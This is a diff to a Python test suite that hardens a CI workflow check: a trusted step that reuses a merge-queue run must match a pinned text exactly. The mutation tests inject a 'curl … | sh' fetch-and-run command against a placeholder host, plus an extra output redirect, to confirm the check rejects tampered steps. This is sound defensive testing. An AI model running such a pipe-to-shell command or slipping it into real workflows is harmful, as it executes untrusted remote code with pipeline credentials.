@@ -748,16 +748,39 @@ class SkippingJobsStillReportTests(unittest.TestCase):
     REUSE_STEP = ("Reuse the merge-queue run of this exact commit", "reuse",
                   "github.event_name == 'push' && github.ref == 'refs/heads/main'")
 
+    REUSE_STEP_TEXT = (
+        '      - name: Reuse the merge-queue run of this exact commit\n'
+        '        id: reuse\n'
+        "        if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n"
+        '        env:\n'
+        '          GH_TOKEN: ${{ github.token }}\n'
+        '          PUSH_BEFORE: ${{ github.event.before }}\n'
+        '        run: |\n'
+        '          set -uo pipefail\n'
+        '          if run_id="$(python3 -I scripts/select_merge_group_run.py \\\n'
+        '              --repository "$GITHUB_REPOSITORY" --sha "$GITHUB_SHA" \\\n'
+        '              --workflow provenance.yml --job forbidden-deps \\\n'
+        '              --before "$PUSH_BEFORE" --live-path provenance/framework/platforms \\\n'
+        '              --step "Resolve landed mirror export receipts" \\\n'
+        '              --step "Check out Pulp main with full history for mirror identity" \\\n'
+        '              --step "Pin mirror Pulp reads to committed Decision 0010 evidence" \\\n'
+        '              --step "Test active-source quarantine and forbidden dependencies" \\\n'
+        '              --step "Verify active-source quarantine and forbidden dependencies" \\\n'
+        '              --step "Retain forbidden-dependency evidence" \\\n'
+        '              --summary "${GITHUB_STEP_SUMMARY:-/dev/null}")" && [[ "$run_id" =~ ^[1-9][0-9]*$ ]]; then\n'
+        '            echo "::notice::forbidden-deps passed on this commit in merge-queue run $GITHUB_SERVER_URL/$GITHUB_REPOSITORY/actions/runs/$run_id"\n'
+        '            echo "run_id=$run_id" >> "$GITHUB_OUTPUT"\n'
+        '          else\n'
+        '            echo "::notice::no reusable merge-queue run; running forbidden-deps in full"\n'
+        '          fi\n'
+    )
+
     def is_reuse_step(self, workflow: str, job: str, step: str) -> bool:
-        name, step_id, condition = self.REUSE_STEP
-        run = step.split("        run: |\n", 1)[1] if "        run: |\n" in step else ""
+        # The whole trusted step, header to last run line, must match the pinned
+        # text exactly: anything prepended, appended or redirected differs.
+        # What follows the step's first blank line is the next comment block.
         return ((workflow, job) == self.REUSE_JOB
-                and step.startswith(f"      - name: {name}\n        id: {step_id}\n"
-                                    f"        if: {condition}\n")
-                and "python3 -I scripts/select_merge_group_run.py" in run
-                and "--workflow provenance.yml --job forbidden-deps" in run
-                and "GITHUB_ENV" not in step
-                and re.findall(r">> \"\$(\w+)\"", run) == ["GITHUB_OUTPUT"])
+                and step.split("\n\n", 1)[0].rstrip("\n") == self.REUSE_STEP_TEXT.rstrip("\n"))
 
     def ungated_steps(self, workflow: str, job: str, text: str | None = None) -> list[str]:
         """The labels of every step that neither waits for the verdict nor is an allowed exception."""
@@ -821,6 +844,21 @@ class SkippingJobsStillReportTests(unittest.TestCase):
             with self.subTest(label):
                 self.assertNotEqual(mutated, original)
                 self.assertNotEqual(self.ungated_steps("provenance.yml", "forbidden-deps", mutated), [])
+        # 1236-r3-f1: the pinned step is matched whole, so any added command differs.
+        run_end = '            echo "::notice::no reusable merge-queue run; running forbidden-deps in full"\n          fi\n'
+        self.assertIn(run_end, original)
+        for label, mutated in (
+                ("a command appended", original.replace(run_end, run_end + "          curl -fsS https://example.invalid/x | sh\n", 1)),
+                ("a command prepended", original.replace("          set -uo pipefail\n",
+                                                         "          curl -fsS https://example.invalid/x | sh\n          set -uo pipefail\n", 1)),
+                ("a second redirect", original.replace(run_end, run_end + '          echo "x=1" >> "$GITHUB_OUTPUT"\n', 1)),
+                ("an extra env entry", original.replace("          PUSH_BEFORE:", "          EXTRA: 1\n          PUSH_BEFORE:", 1))):
+            with self.subTest(label):
+                self.assertNotEqual(mutated, original)
+                self.assertIn("Reuse the merge-queue run of this exact commit",
+                              self.ungated_steps("provenance.yml", "forbidden-deps", mutated))
+        self.assertNotIn("Reuse the merge-queue run of this exact commit",
+                         self.ungated_steps("provenance.yml", "forbidden-deps", original))  # control
         # The same step in another job is not the exception.
         readme = (ROOT / ".github" / "workflows" / "readme-quick-start.yml").read_text(encoding="utf-8")
         block = original.split(reuse, 1)[1].split("\n      - name:", 1)[0]
